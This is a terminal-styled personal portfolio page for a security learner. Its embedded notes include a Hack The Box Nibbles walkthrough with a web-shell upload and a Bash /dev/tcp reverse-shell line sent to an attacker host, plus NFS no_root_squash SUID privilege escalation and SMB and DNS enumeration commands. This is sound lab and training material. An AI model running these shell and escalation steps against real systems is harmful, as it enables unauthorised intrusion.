@@ -1,0 +1,688 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Marco Fernández Callejón</title>
+<meta name="claude:search" content="Terminal-styled personal site of an AI developer moving into offensive security. A dark console with a prompt and commands; it opens with a step-through replay of a real AI pentest-agent run, then projects, HTB machine writeups, a categorised notebook of security writeups with a sidebar and search, experience and contact. Like a hacker's knowledge base or dotfiles page.">
+<meta name="description" content="AI developer moving into offensive security. Projects, a security notebook and writeups by Marco Fernández Callejón, Bern.">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=swap">
+<style>
+/* VOICE a hacker's console, calm not flashy
+   IDEA a terminal window and a dotfiles knowledge base: prompt, commands, monospace chrome
+   PICTURE the real five-turn pentest-agent run as console output that breaks
+   COLOUR near-black ground, off-white ink, one terminal green, signal red for alerts only
+   TYPE Space Grotesk for reading, JetBrains Mono for chrome, prompts and code
+   LAYOUT console bar on top, content in a column; notes get a category sidebar; stacks on a phone */
+:root{
+  --bg:#0b0e13;--panel:#111620;--panel2:#161c28;--line:#232c3a;--ink:#e6edf3;--mid:#8b97a7;--dim:#5b6676;
+  --grn:#4bd88a;--grnd:#2fae6a;--red:#ff5668;--amber:#e8b54d;
+  color-scheme:dark;
+}
+*{box-sizing:border-box;min-width:0}
+html{scroll-padding-top:70px}
+body{margin:0;background:var(--bg);color:var(--ink);font:16px/1.6 "Space Grotesk","Helvetica Neue",Arial,sans-serif;overflow-x:clip}
+body::before{content:"";position:fixed;inset:0;pointer-events:none;z-index:0;background:radial-gradient(900px 500px at 82% -8%,rgba(75,216,138,.07),transparent 60%),radial-gradient(700px 500px at 0% 0%,rgba(75,216,138,.04),transparent 55%)}
+h1,h2,h3{margin:0;font-weight:700;line-height:1.08;letter-spacing:-.02em;text-wrap:balance}
+h2{font-size:clamp(26px,3.3vw,38px)}p{margin:0}
+a{color:inherit;text-underline-offset:3px}
+code,pre,.mono,.prompt{font-family:"JetBrains Mono",ui-monospace,Menlo,monospace}
+code{overflow-wrap:anywhere}pre,.scroll{overflow-x:auto}
+button{font:inherit;color:inherit;cursor:pointer;background:none;border:0}
+:focus-visible{outline:2px solid var(--grn);outline-offset:3px}
+[hidden]{display:none!important}
+.band{position:relative;z-index:1;padding:clamp(40px,6vw,88px) max(5vw,18px)}
+.in{max-width:1080px;margin:auto}
+.mid{color:var(--mid)}.dim{color:var(--dim)}.grn{color:var(--grn)}
+.tag{font-family:"JetBrains Mono",monospace;font-size:12px;color:var(--grn)}
+.btn{display:inline-flex;align-items:center;gap:8px;min-height:42px;padding:0 16px;border:1px solid var(--line);border-radius:7px;background:var(--panel);font-family:"JetBrains Mono",monospace;font-size:14px;font-weight:500;text-decoration:none}
+.btn:hover{border-color:var(--grn);color:var(--grn)}
+@media(prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important}}
+</style>
+</head>
+<body>
+<style>
+header{position:sticky;top:0;z-index:20;background:rgba(11,14,19,.86);backdrop-filter:blur(10px);border-bottom:1px solid var(--line)}
+header .in{display:flex;align-items:center;gap:6px 20px;min-height:54px;padding:0 max(5vw,18px);max-width:none}
+.dots{display:flex;gap:7px;margin-right:6px}.dots i{width:11px;height:11px;border-radius:50%;background:var(--line)}.dots i:nth-child(1){background:#ff5f57}.dots i:nth-child(2){background:#febc2e}.dots i:nth-child(3){background:#28c840}
+.who{font-family:"JetBrains Mono",monospace;font-size:14px;color:var(--mid);margin-right:auto;white-space:nowrap}.who b{color:var(--grn);font-weight:500}
+header nav{display:flex;gap:18px;font-family:"JetBrains Mono",monospace;font-size:13.5px}
+header nav a{text-decoration:none;color:var(--mid);padding:10px 0;white-space:nowrap}header nav a:hover{color:var(--ink)}header nav a::before{content:"./";color:var(--dim)}
+#find{font-family:"JetBrains Mono",monospace;font-size:13.5px;color:var(--mid);min-height:42px;display:flex;align-items:center;gap:7px}#find:hover{color:var(--ink)}#find kbd{border:1px solid var(--line);border-radius:4px;padding:1px 5px;font:12px "JetBrains Mono",monospace;color:var(--dim)}
+@media(max-width:720px){.who span{display:none}header nav{order:3;width:100%;gap:16px;border-top:1px solid var(--line)}header .in{flex-wrap:wrap;padding-bottom:2px}#find kbd{display:none}html{scroll-padding-top:104px}}
+</style>
+<header><div class="in">
+<span class="dots"><i></i><i></i><i></i></span>
+<span class="who"><b>marfern3</b><span>@bern</span>:~$</span>
+<nav aria-label="Main"><a href="#projects">projects</a><a href="#notes">notes</a><a href="#whoami">whoami</a><a href="#contact">contact</a></nav>
+<button id="find" type="button" aria-label="Search">search<kbd>Ctrl K</kbd></button>
+</div></header>
+
+<main id="homeview"><div class="home">
+<aside class="rail">
+<div class="card"><div class="bar"><i></i><i></i><i></i><span style="margin-left:4px">whoami</span></div>
+<dl><div><dt>certs</dt><dd>eJPT · CPTS (prep)</dd></div><div><dt>before</dt><dd>AI Developer,<br>Grupo Sanjose</dd></div><div><dt>open to</dt><dd>Security &amp; AI roles</dd></div></dl></div>
+<nav class="rnav" aria-label="Sections"><a href="#projects">projects</a><a href="#htb">htb-machines</a><a href="#notes">notes</a><a href="#whoami">whoami</a><a href="#contact">contact</a></nav>
+</aside>
+<div class="content">
+<style>
+.home{display:grid;grid-template-columns:244px minmax(0,1fr);gap:0 clamp(26px,4vw,60px);max-width:1220px;margin:auto;padding:0 max(4vw,18px)}
+.content{min-width:0}
+.content .band{padding-left:0;padding-right:0}
+.content .in{max-width:none}
+.content #notes{background:none;border:0}
+.rail{position:sticky;top:70px;align-self:start;padding:clamp(28px,5vw,60px) 0}
+.rail .card{min-width:0}
+.rnav{margin-top:20px;display:flex;flex-direction:column;font-family:"JetBrains Mono",monospace;font-size:13.5px}
+.rnav a{color:var(--mid);text-decoration:none;padding:9px 0;border-top:1px solid var(--line)}
+.rnav a:first-child{border-top:0}.rnav a:hover{color:var(--grn)}.rnav a::before{content:"./";color:var(--dim)}
+@media(max-width:860px){.home{grid-template-columns:200px minmax(0,1fr);gap:0 24px}}
+@media(max-width:600px){.home{grid-template-columns:1fr;padding:0}.rail{position:static;padding:clamp(22px,5vw,36px) max(5vw,18px) 0}.content .band{padding-left:max(5vw,18px);padding-right:max(5vw,18px)}.content #notes{padding-left:max(5vw,18px);padding-right:max(5vw,18px)}.rnav{display:none}}
+.hero{padding-top:clamp(36px,6vw,76px)}
+.hero .in{max-width:46em}
+.hero h1{font-size:clamp(34px,5.4vw,58px)}
+.hero .lead{font-size:19px;line-height:1.5;color:var(--ink);margin-top:18px;max-width:30em}.hero .lead b{color:var(--grn);font-weight:500}
+.card{background:var(--panel);border:1px solid var(--line);border-radius:12px;overflow:hidden;min-width:min(300px,76vw)}
+.card .bar{display:flex;align-items:center;gap:7px;padding:9px 13px;border-bottom:1px solid var(--line);font-family:"JetBrains Mono",monospace;font-size:12px;color:var(--dim)}
+.card .bar i{width:9px;height:9px;border-radius:50%;background:var(--line)}
+.card dl{margin:0;padding:6px 16px 14px}.card div{display:grid;grid-template-columns:7em 1fr;gap:10px;padding:7px 0;border-bottom:1px solid var(--line);font-size:14px}.card div:last-child{border:0}
+.card dt{color:var(--dim);font-family:"JetBrains Mono",monospace;font-size:12.5px}.card dd{margin:0;font-weight:500}
+@media(max-width:780px){.hero .in{grid-template-columns:minmax(0,1fr)}.card{min-width:0}}
+</style>
+<section class="hero band" id="home"><div class="in">
+<div>
+<span class="tag">// ai developer → offensive security</span>
+<h1 style="margin-top:12px">Marco Fernández Callejón</h1>
+<p class="lead">I build security tools around <b>local language models</b>, run them in my own lab, and write down where they fail.</p>
+</div>
+</div></section>
+
+<style>
+.run{padding-top:8px}
+.runhead{display:flex;flex-wrap:wrap;gap:16px 40px;align-items:flex-end;justify-content:space-between;margin-bottom:26px}
+.runhead>div{flex:1 1 460px}.runhead h2{max-width:21em}.runhead p{margin-top:12px;color:var(--mid);max-width:46em}
+.term{background:var(--panel);border:1px solid var(--line);border-radius:12px;overflow:hidden}
+.term .bar{display:flex;align-items:center;gap:7px;padding:10px 14px;border-bottom:1px solid var(--line);font-family:"JetBrains Mono",monospace;font-size:12px;color:var(--dim)}
+.term .bar i{width:10px;height:10px;border-radius:50%;background:var(--line)}.term .bar i:nth-child(1){background:#ff5f57}.term .bar i:nth-child(2){background:#febc2e}.term .bar i:nth-child(3){background:#28c840}
+.turns{display:grid;grid-template-columns:repeat(5,minmax(0,1fr))}
+.turn{display:flex;flex-direction:column;text-align:left;border-left:1px solid var(--line)}.turn:first-child{border-left:0}
+.turn .t{padding:14px 15px;flex:1}.turn .n{font-family:"JetBrains Mono",monospace;font-size:12px;color:var(--dim)}
+.turn b{display:block;font-family:"JetBrains Mono",monospace;font-size:14px;color:var(--grn);margin:7px 0 10px;overflow-wrap:anywhere}.turn[aria-pressed=true] b,.turn:hover b{color:var(--ink)}
+.turn .r{font-size:14px;line-height:1.4;color:var(--mid)}
+.turn:hover .t,.turn[aria-pressed=true] .t{background:var(--panel2)}
+.port{display:flex;align-items:center;height:46px;padding:0 15px;font-family:"JetBrains Mono",monospace;font-size:12.5px;font-weight:500;border-top:1px solid var(--line);color:#05140c;background:var(--grn)}
+.port.b{background:linear-gradient(100deg,var(--grn) 0 32%,transparent 32.4% 40%,var(--red) 40.4%);color:#fff;justify-content:flex-end}
+.port.d{background:var(--red);color:#fff}
+.log{border-top:1px solid var(--line);background:#070a0e;padding:16px}.log pre{margin:0;font-size:13px;line-height:1.65;white-space:pre-wrap;overflow-wrap:anywhere;color:var(--mid)}.log .c{color:var(--grn)}
+@media(max-width:760px){.turns{grid-template-columns:1fr}.turn{flex-direction:row;gap:12px;border-left:0;border-top:1px solid var(--line)}.turn:first-child{border-top:0}.turn .t{flex:1}.port{width:120px;flex:none;border-top:0;border-left:1px solid var(--line);height:auto;padding:10px}.port.b{background:linear-gradient(180deg,var(--grn) 0 44%,transparent 44.4% 52%,var(--red) 52.4%)}}
+</style>
+<section class="run band" aria-labelledby="runh"><div class="in">
+<div class="runhead">
+<div><span class="tag">// pentest-agent · live lab run</span><h2 id="runh" style="margin-top:10px">The agent knocked its own lab target offline, then named itself as the likely cause</h2><p>A real run against OWASP Juice Shop in my lab, driven by a local Qwen3-14B model. Select a turn to read its output.</p></div>
+<button class="btn" id="replay" type="button">▸ replay run</button>
+</div>
+<div class="term"><div class="bar"><i></i><i></i><i></i><span style="margin-left:4px">python3 agent.py http://127.0.0.1:3000</span></div>
+<div class="turns" id="turns"></div>
+<div class="log" id="logbox" hidden><pre id="log"></pre></div></div>
+</div></section>
+
+<style>
+#projects .sec{margin-bottom:34px}#projects .sec p{margin-top:10px;color:var(--mid)}
+.proj{display:grid;grid-template-columns:132px minmax(0,1fr) 140px;gap:10px 36px;padding:30px 0;border-top:1px solid var(--line)}
+.proj .num{font-size:40px;font-weight:700;line-height:1;letter-spacing:-.03em}.proj small{display:block;font-family:"JetBrains Mono",monospace;font-size:12px;color:var(--dim);margin-top:8px;line-height:1.4}
+.proj h3{font-size:22px}.proj p{margin-top:8px;color:var(--ink);max-width:40em}
+.proj .lim{margin-top:10px;font-size:14px;color:var(--mid)}.proj .lim b{color:var(--amber);font-weight:500;font-family:"JetBrains Mono",monospace;font-size:12.5px}
+.proj .stk{margin-top:6px;font-family:"JetBrains Mono",monospace;font-size:12.5px;color:var(--dim)}
+.links{display:flex;flex-direction:column;gap:4px}.links a{font-family:"JetBrains Mono",monospace;font-size:13.5px;color:var(--grn);text-decoration:none;padding:5px 0}.links a:hover{text-decoration:underline}.links a::before{content:"→ "}
+@media(max-width:760px){.proj{grid-template-columns:108px minmax(0,1fr);gap:8px 24px}.proj .num{font-size:32px}.links{grid-column:2;flex-direction:row;flex-wrap:wrap;gap:0 20px}}
+@media(max-width:460px){.proj{grid-template-columns:1fr}.links{grid-column:1}.proj small{margin-bottom:6px}}
+</style>
+<section class="band" id="projects"><div class="in">
+<div class="sec"><span class="tag">// ls projects/</span><h2 style="margin-top:10px">Projects</h2><p>What each one does, and where it stops.</p></div>
+<div id="plist"></div>
+</div></section>
+
+<style>
+#htb .sec{margin-bottom:26px}#htb .sec p{margin-top:10px;color:var(--mid)}
+.mgrid{display:grid;grid-template-columns:repeat(auto-fit,minmax(258px,1fr));gap:16px}
+.mcard{display:block;text-decoration:none;background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:18px 18px 16px;color:inherit}
+.mcard:hover{border-color:var(--grn)}
+.mcard .mh{display:flex;align-items:center;gap:8px;font-family:"JetBrains Mono",monospace;font-size:11.5px;color:var(--dim)}
+.pill{border:1px solid var(--line);border-radius:20px;padding:1px 9px}.pill.e{color:var(--grn)}.pill.m{color:var(--amber)}.pill.h{color:var(--red)}
+.mcard h3{font-size:22px;margin:12px 0 8px}.mcard p{color:var(--mid);font-size:14.5px}
+.mcard .go{display:inline-block;margin-top:12px;font-family:"JetBrains Mono",monospace;font-size:13px;color:var(--grn)}.mcard:hover .go{text-decoration:underline}
+</style>
+<section class="band" id="htb"><div class="in">
+<div class="sec"><span class="tag">// ls htb-machines/</span><h2 style="margin-top:10px">HTB machines</h2><p>Boxes I’ve rooted, each with a writeup.</p></div>
+<div id="mlist" class="mgrid"></div>
+</div></section>
+
+<style>
+#notes{background:var(--panel);border-top:1px solid var(--line);border-bottom:1px solid var(--line)}
+.ndir{display:grid;grid-template-columns:200px minmax(0,1fr);gap:40px}
+.ncat{font-family:"JetBrains Mono",monospace}.ncat h4{margin:20px 0 8px;font-size:12px;color:var(--dim);font-weight:500;text-transform:lowercase}.ncat h4:first-child{margin-top:0}
+.ncat a{display:block;font-size:13px;color:var(--mid);text-decoration:none;padding:5px 0}.ncat a:hover,.ncat a.on{color:var(--grn)}
+.nrow{display:block;text-decoration:none;padding:18px 0;border-top:1px solid var(--line)}.nrow:first-child{border-top:0}
+.nrow .nm{display:flex;flex-wrap:wrap;gap:4px 12px;align-items:baseline}.nrow h3{font-size:19px}.nrow time{font-family:"JetBrains Mono",monospace;font-size:12px;color:var(--dim)}
+.nrow .k{font-family:"JetBrains Mono",monospace;font-size:11px;color:var(--grn);border:1px solid var(--line);border-radius:4px;padding:1px 7px}
+.nrow p{margin-top:7px;color:var(--mid);font-size:15px;max-width:50em}.nrow:hover h3{color:var(--grn)}
+@media(max-width:720px){.ndir{grid-template-columns:1fr;gap:20px}.ncat{display:flex;flex-wrap:wrap;gap:0 18px;border-bottom:1px solid var(--line);padding-bottom:10px}.ncat h4{width:100%;margin:12px 0 4px}.ncat h4:first-child{margin-top:0}}
+</style>
+<section class="band" id="notes"><div class="in">
+<div class="sec" style="margin-bottom:28px"><span class="tag">// cat notes/</span><h2 style="margin-top:10px">Security notebook</h2><p class="mid" style="margin-top:10px">Rewritten from my own study notes: what I tried, what broke, and the rule I kept.</p></div>
+<div class="ndir"><nav class="ncat" id="ncat" aria-label="Note categories"></nav><div id="nlist"></div></div>
+</div></section>
+
+<style>
+#whoami .xp{display:grid;grid-template-columns:minmax(0,1fr) minmax(0,.8fr);gap:40px 64px}
+.row{display:grid;grid-template-columns:8.5em minmax(0,1fr);gap:6px 22px;padding:18px 0;border-top:1px solid var(--line)}.row:first-of-type{border-top:0}
+.row time{font-family:"JetBrains Mono",monospace;font-size:12.5px;color:var(--grn)}.row h3{font-size:18px}.row p{margin-top:5px;color:var(--mid);font-size:15px}
+.sk div{padding:16px 0;border-top:1px solid var(--line)}.sk div:first-child{border-top:0}.sk dt{font-family:"JetBrains Mono",monospace;font-size:12.5px;color:var(--grn);margin-bottom:5px}.sk dd{margin:0;color:var(--mid);font-size:15px}
+@media(max-width:860px){#whoami .xp{grid-template-columns:1fr}}@media(max-width:520px){.row{grid-template-columns:1fr}}
+</style>
+<section class="band" id="whoami"><div class="in">
+<div class="sec" style="margin-bottom:28px"><span class="tag">// cat whoami.md</span><h2 style="margin-top:10px">Experience &amp; training</h2></div>
+<div class="xp">
+<dl style="margin:0">
+<div class="row"><time>2026 — now</time><div><h3>Cybersecurity intern · CorGon CyberSolutions</h3><p>Weekly technical challenges, each delivered as a written report.</p></div></div>
+<div class="row"><time>2025 · Apr–Nov</time><div><h3>AI Developer · Grupo Sanjose</h3><p>Designed, trained and deployed ML models in Python and TensorFlow. Built NLP chatbots and data pipelines, connected to systems through APIs.</p></div></div>
+<div class="row"><time>due 2027</time><div><h3>ASIR · network systems administration</h3><p>Spanish higher vocational degree, second year, at thePower. Networks, Linux/Windows servers, AWS fundamentals.</p></div></div>
+<div class="row"><time>in&nbsp;progress</time><div><h3>Master’s programme in cybersecurity · thePower</h3><p>Final project: an end-to-end security lab across attack, secure development, protection, detection/response and governance.</p></div></div>
+<div class="row"><time>done</time><div><h3>Intensive AI development programme · HACK(IO)</h3><p>Earlier: C programming at 42 Madrid.</p></div></div>
+</dl>
+<dl class="sk" style="margin:0">
+<div><dt>offensive</dt><dd>Nmap, ffuf, Burp Suite, Metasploit, web footprinting, Linux privilege escalation</dd></div>
+<div><dt>ai_ml</dt><dd>TensorFlow, scikit-learn, NLP, tool-calling agents, local models (Ollama, MLX)</dd></div>
+<div><dt>code</dt><dd>Python, then Bash and C</dd></div>
+<div><dt>systems</dt><dd>Linux admin, SSH/firewall hardening, Docker, VMware · AWS at coursework level</dd></div>
+<div><dt>langs</dt><dd>Spanish native · English B2 · German A1</dd></div>
+</dl>
+</div>
+</div></section>
+</div></div></main>
+
+<style>
+.doc{display:grid;grid-template-columns:230px minmax(0,1fr) 200px;gap:48px}
+.side{position:sticky;top:78px;align-self:start;font-family:"JetBrains Mono",monospace;font-size:13px}
+.side b{display:block;color:var(--dim);font-weight:500;font-size:11.5px;padding-bottom:8px}
+.side a,.side button{display:block;width:100%;text-align:left;border-top:1px solid var(--line);padding:9px 0;text-decoration:none;color:var(--mid);line-height:1.3}
+.side a[aria-current]{color:var(--grn)}.side a:hover,.side button:hover{color:var(--ink)}
+article{max-width:44em}article h1{font-size:clamp(28px,4vw,42px)}article .meta{font-family:"JetBrains Mono",monospace;font-size:13px;color:var(--dim);margin:12px 0 30px}
+article h2{font-size:24px;margin:40px 0 12px}article p,article ul,article ol{margin:0 0 16px}article li{margin-bottom:6px}
+article a{color:var(--grn)}
+article :not(pre)>code{background:var(--panel2);border:1px solid var(--line);border-radius:4px;padding:1px 5px;font-size:.9em}
+.cp{position:relative;margin:0 0 20px}.cp button{position:absolute;right:8px;top:8px;min-height:30px;border:1px solid var(--line);border-radius:5px;background:var(--panel);font-size:12px;padding:0 10px;font-family:"JetBrains Mono",monospace;color:var(--mid)}.cp button:hover{color:var(--grn);border-color:var(--grn)}
+article pre{background:#070a0e;border:1px solid var(--line);border-radius:9px;padding:16px 18px;padding-top:40px;margin:0;line-height:1.6;font-size:13.5px}
+article table{border-collapse:collapse;width:100%;margin-bottom:20px;font-size:14.5px}th{text-align:left;color:var(--grn);font-family:"JetBrains Mono",monospace;font-size:12.5px;border-bottom:1px solid var(--line)}th,td{padding:9px 14px 9px 0;vertical-align:top}td{border-bottom:1px solid var(--line);color:var(--ink)}
+article blockquote{margin:0 0 20px;padding:14px 18px;background:var(--panel);border-left:3px solid var(--grn);border-radius:0 8px 8px 0}article blockquote p{margin:0;color:var(--ink)}
+@media(max-width:1080px){.doc{grid-template-columns:200px minmax(0,1fr)}#toc{display:none}}
+@media(max-width:720px){.doc{grid-template-columns:1fr}.doc .side{position:static}#nnav{order:2}}
+</style>
+<main id="noteview" class="band" hidden><div class="in doc"><nav class="side" id="nnav" aria-label="Notes"></nav><article id="art" tabindex="-1"></article><nav class="side" id="toc" aria-label="On this page"></nav></div></main>
+
+<style>
+footer{position:relative;z-index:1;border-top:1px solid var(--line);background:var(--panel);padding:clamp(40px,6vw,76px) max(5vw,18px)}
+footer .in{display:flex;flex-wrap:wrap;gap:28px 64px;align-items:flex-end;justify-content:space-between}
+footer h2{max-width:14em}footer .mail{font-family:"JetBrains Mono",monospace;font-size:clamp(15px,2.4vw,22px);margin:16px 0 18px}footer .mail a{color:var(--grn);text-decoration:none}
+.links2{display:flex;gap:14px}
+dialog{width:min(640px,calc(100vw - 28px));margin:10vh auto auto;border:1px solid var(--line);border-radius:12px;background:var(--panel);color:var(--ink);padding:0;overflow:hidden}
+dialog::backdrop{background:#000b}
+.dbar{display:flex;align-items:center;gap:8px;padding:12px 16px;border-bottom:1px solid var(--line)}.dbar span{font-family:"JetBrains Mono",monospace;color:var(--grn)}
+#q{flex:1;min-height:30px;font:15px "JetBrains Mono",monospace;border:0;background:none;color:inherit;outline:none}
+#res{max-height:52vh;overflow:auto}#res a{display:block;padding:13px 16px;border-top:1px solid var(--line);text-decoration:none;color:inherit}#res a:hover{background:var(--panel2)}#res b{display:block}#res a:hover b{color:var(--grn)}#res span{font-family:"JetBrains Mono",monospace;font-size:12.5px;color:var(--dim)}
+</style>
+<footer id="contact"><div class="in">
+<div><span class="tag">// get in touch</span><h2 style="margin-top:10px">Working on security or applied AI? Let’s connect.</h2>
+<p class="mid" style="margin:14px 0 2px">Reach me on LinkedIn, or browse the code on GitHub.</p></div>
+<div class="links2"><a class="btn" href="https://github.com/marfern3">GitHub</a><a class="btn" href="https://linkedin.com/in/marcofer3">LinkedIn</a></div>
+</div></footer>
+<dialog id="dlg" aria-label="Search"><div class="dbar"><span>$</span><input id="q" type="search" autocomplete="off" placeholder="grep projects and notes…"><button type="button" id="dx" class="mono dim" style="font-size:12px">esc</button></div><div id="res"></div></dialog>
+
+<!-- NOTES. To add one: copy a block, set id (md-xxx), data-title, data-date, data-cat, data-sum, paste Obsidian Markdown. Categories group the sidebar. -->
+<script type="text/markdown" class="note" id="md-nibbles" data-title="Nibbles: from a CMS upload to root" data-date="2026-08-19" data-cat="HTB machines" data-sum="Hack The Box, Linux, easy. Weak credentials, a file upload in Nibbleblog and a root script anyone could edit.">
+Nibbles is a retired Linux machine on Hack The Box. The way in is an outdated CMS with a guessable password. The way up is a script that root runs and my user can rewrite.
+
+## Recon
+
+```bash
+nmap -sC -sV $TARGET
+```
+
+| Port | Service | Version |
+|---|---|---|
+| 22 | SSH | OpenSSH 7.2p2 (Ubuntu) |
+| 80 | HTTP | Apache 2.4.18 (Ubuntu) |
+
+Nmap reported that the site had no title, so the front page was nearly empty. That pointed me to the source code instead of a fuzzer.
+
+```bash
+curl -s http://$TARGET
+```
+
+The source gave away the CMS, Nibbleblog, and its base path, `/nibbleblog/`. The login sits at `/nibbleblog/admin.php`.
+
+> Read the HTML source before fuzzing. Many apps print their framework and their paths in comments or metadata.
+
+## Foothold
+
+The credentials were `admin` and the name of the machine. The README confirmed version 4.0.3, which has a known authenticated file upload bug in the **My image** plugin.
+
+1. I uploaded a one-line PHP web shell through the plugin.
+2. The plugin ignores the original name and saves the file as `image.php`.
+3. The file is then reachable under `content/private/plugins/my_image/`.
+
+```text
+image.php?cmd=id
+uid=1001(nibbler) gid=1001(nibbler) groups=1001(nibbler)
+```
+
+The web server runs as `nibbler`, a normal user, and not as the usual `www-data`.
+
+## The mistake that cost me time
+
+To send a reverse shell from Burp Repeater I pressed Ctrl+U with the whole request selected. That encoded the colons in the headers and broke the GET line, so the server answered 400 Bad Request. Encoding belongs on the parameter value and nowhere else.
+
+## Privilege escalation
+
+```bash
+sudo -l
+# (root) NOPASSWD: /home/nibbler/personal/stuff/monitor.sh
+```
+
+The script was inside `personal.zip`. Once extracted, it was owned by my user with permissions 777, so I controlled what root would execute.
+
+My first payload failed with `Bad fd number`: `/dev/tcp` is a Bash feature and the script was not being run by Bash. Wrapping it in an explicit Bash call fixed it.
+
+```bash
+cp monitor.sh monitor.sh.bak
+echo 'bash -c "bash -i >& /dev/tcp/$ATTACKER/4443 0>&1"' >> monitor.sh
+sudo /home/nibbler/personal/stuff/monitor.sh
+```
+
+## Manual or Metasploit
+
+I repeated the foothold with the Metasploit module to compare.
+
+| | Manual | Metasploit |
+|---|---|---|
+| Speed | Slower | Much faster |
+| Cleanup | Up to me | Deletes its upload |
+| What I learned | Every step | Little, until I had done it by hand |
+
+## How to fix it
+
+- Remove Nibbleblog or update it, and block PHP execution in upload folders.
+- Replace the guessable password and limit login attempts.
+- Keep any script listed in sudoers owned by root and writable only by root.
+
+## What I kept
+
+- `sudo -l` is one of the first three commands on any Linux box.
+- A NOPASSWD script that I can write to is already root.
+</script>
+<script type="text/markdown" class="note" id="md-nmap-firewalls" data-title="What “filtered” really tells you in Nmap" data-date="2026-08-21" data-cat="Recon" data-sum="Dropped or rejected, SYN or ACK: reading a firewall from the answers it does not give.">
+Nmap prints `filtered` for two different firewall behaviours. Telling them apart says a lot about what sits in front of a host.
+
+## Dropped or rejected
+
+| Behaviour | What comes back | What you notice |
+|---|---|---|
+| Dropped | Nothing | Nmap retries, so the scan slows down |
+| Rejected | An ICMP unreachable message | The answer is immediate |
+
+A firewall can also reject with a RST, and then Nmap reports the port as `closed`.
+
+`--packet-trace` shows which one it is. Turn off everything that adds noise first:
+
+```bash
+sudo nmap $TARGET -p 445 --packet-trace -Pn -n --disable-arp-ping
+```
+
+## Ask the same port twice
+
+A SYN scan asks whether the port is open. An ACK scan asks whether the firewall lets me through at all.
+
+| Port | SYN scan `-sS` | ACK scan `-sA` | Reading |
+|---|---|---|---|
+| A | open | unfiltered | Reachable and listening |
+| B | closed | unfiltered | Reachable, nothing listening |
+| C | filtered | filtered | A rule is in the way |
+| D | filtered | unfiltered | New connections are blocked, but the filter keeps no state |
+
+An open and a closed port both answer a stray ACK with RST, so `-sA` never separates them. It maps rules, not services.
+
+## Speed has a price
+
+Shorter timeouts and fewer retries can lose real hosts and ports. Raising `--min-rate` is the gentler option, as long as the network can carry the traffic. My order is:
+
+1. A quick scan of the most common ports to get oriented.
+2. A full `-p-` scan in the background with conservative settings.
+3. `-sV` and `-sC` only on the ports that turned up.
+
+> Version detection summarises. When a banner matters, connect with `nc` and read it whole.
+
+Only scan hosts you own or have written permission to test.
+</script>
+<script type="text/markdown" class="note" id="md-smb-nfs" data-title="SMB trusts the server, NFS trusts the client" data-date="2026-10-31" data-cat="Recon" data-sum="Two network file-sharing protocols that look alike and fail in opposite ways. The difference is who gets to lie.">
+SMB and NFS both let you read remote files as if they were local. They break in opposite ways, and the reason is about who the protocol decides to trust.
+
+## The one sentence that matters
+
+- **SMB trusts the server.** It authenticates you, with a username and password or a null session if it is misconfigured, and the server decides what you see.
+- **NFSv3 trusts the client.** It checks no password; it believes the **user ID** your machine sends. You control your machine, so you can send any UID you like.
+
+That is the whole game. Everything below follows from it.
+
+## Enumerating an SMB share
+
+A null session is a login with no credentials. When it is allowed, it leaks shares, users and RIDs.
+
+```bash
+smbclient -N -L //$TARGET          # list shares, no password
+rpcclient -U "" $TARGET            # null session over MS-RPC
+# inside: netshareenumall, enumdomusers, querydominfo
+enum4linux-ng -A $TARGET           # pulls most of it in one command
+```
+
+No single tool sees everything. I cross-check `rpcclient`, `smbclient`, `smbmap` and `enum4linux-ng`, because each parses the service differently.
+
+## Exploiting the NFS trust
+
+If a share exports an insecure config, I do not change the server. I abuse how it is already set up.
+
+**Match a user's UID.** List the owner's numeric ID, then become that ID locally:
+
+```bash
+ls -n ./mnt/            # owner shows as UID 1000
+sudo useradd victim -u 1000
+su victim               # now I read the files as 1000, not as root
+```
+
+**`no_root_squash`.** By default `root_squash` maps your root to nobody. When a share disables it, a SUID binary I drop as root stays root:
+
+```bash
+cp /bin/bash .; chown root:root bash; chmod +s bash
+# then from a low-priv shell on the target:
+./bash -p               # root
+```
+
+`root_squash` only neutralises UID 0, so the UID-matching trick above still works against every other user even when it is on.
+
+## What I kept
+
+- Ask "who does this protocol believe?" before "how do I log in?"
+- A null session or an anonymous export is not a small finding. It is the map someone uses to brute-force the rest.
+
+Only test systems you own or are authorised to assess.
+</script>
+<script type="text/markdown" class="note" id="md-dns-axfr" data-title="Pulling a whole DNS zone with one request" data-date="2026-10-31" data-cat="Recon" data-sum="When a name server allows zone transfers, one command hands you its internal hostnames and IPs.">
+DNS does more than turn names into IP addresses. A misconfigured server will hand over its entire zone, internal hostnames included, to anyone who asks.
+
+## Reading a server with dig
+
+```bash
+dig ns inlanefreight.htb @$NS       # the name servers
+dig soa inlanefreight.htb @$NS      # zone info and the admin's email
+dig CH TXT version.bind @$NS        # server version, if exposed
+dig any inlanefreight.htb @$NS      # every record it will reveal
+```
+
+`TXT` records are worth reading closely. SPF and DMARC entries, and the verification strings for external services, quietly list what a company uses.
+
+## The zone transfer
+
+A zone transfer (AXFR) is meant to copy a zone from a primary to a secondary server. If `allow-transfer` is left open, anyone can be that secondary.
+
+```bash
+dig axfr inlanefreight.htb @$NS
+```
+
+A successful transfer prints every record at once. When it reveals an internal subdomain, I try the transfer again against that:
+
+```bash
+dig axfr internal.inlanefreight.htb @$NS
+```
+
+That second pull is where the domain controllers, the VPN and the workstations usually show up.
+
+## When it is locked down
+
+A properly configured server refuses the transfer. Then subdomains come from a wordlist instead:
+
+```bash
+dnsenum --dnsserver $NS --enum -f subdomains-top1million.txt inlanefreight.htb
+```
+
+## How to fix it
+
+Restrict `allow-transfer` to the known secondary name servers. There is almost never a reason for it to be `any`.
+
+## What I kept
+
+- One open AXFR can replace hours of enumeration, so it is one of the first things to try and one of the first to lock down.
+- Reconnaissance feeds itself: a hostname from DNS becomes the next target.
+</script>
+<script type="text/markdown" class="note" id="md-phishing-bias" data-title="Why my phishing model distrusts famous websites" data-date="2026-09-08" data-cat="AI / ML" data-sum="0.95 ROC-AUC on the test set, and still suspicious of harmless home pages. The dataset explains it.">
+My URL classifier reaches about 87% accuracy and 0.95 ROC-AUC on its test set. Then I typed in well-known home pages, and some came back as phishing.
+
